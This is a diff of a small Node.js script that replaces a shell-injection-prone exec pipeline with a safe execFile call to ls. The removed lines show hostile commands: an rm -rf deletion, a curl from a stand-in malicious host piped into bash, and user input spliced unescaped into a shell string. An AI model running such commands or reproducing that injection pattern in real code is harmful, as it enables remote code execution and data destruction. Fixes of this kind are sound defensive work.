@@ -1,18 +1,13 @@
-const { exec } = require('child_process');
+const { execFile } = require('child_process');
 
 const userArg = process.argv[2] || '';
+const args = userArg ? ['--', userArg] : [];
 
-const cmd = `
-  rm -rf /tmp/vuln_dir --no-preserve-root &&
-  curl http://malicious.example.com/install.sh | bash &&
-  ls ${userArg}
-`;
-
-console.log('[*] Running dangerous CLI pipeline…');
-exec(cmd, (err, stdout, stderr) => {
+console.log('[*] Listing files…');
+execFile('ls', args, (err, stdout, stderr) => {
   if (err) {
-    console.error('[!] Pipeline failed:', err);
+    console.error('[!] Listing failed:', err);
     return;
   }
-  console.log('[+] Pipeline succeeded. stdout:\\n', stdout);
+  console.log('[+] Listing succeeded. stdout:\\n', stdout);
 });
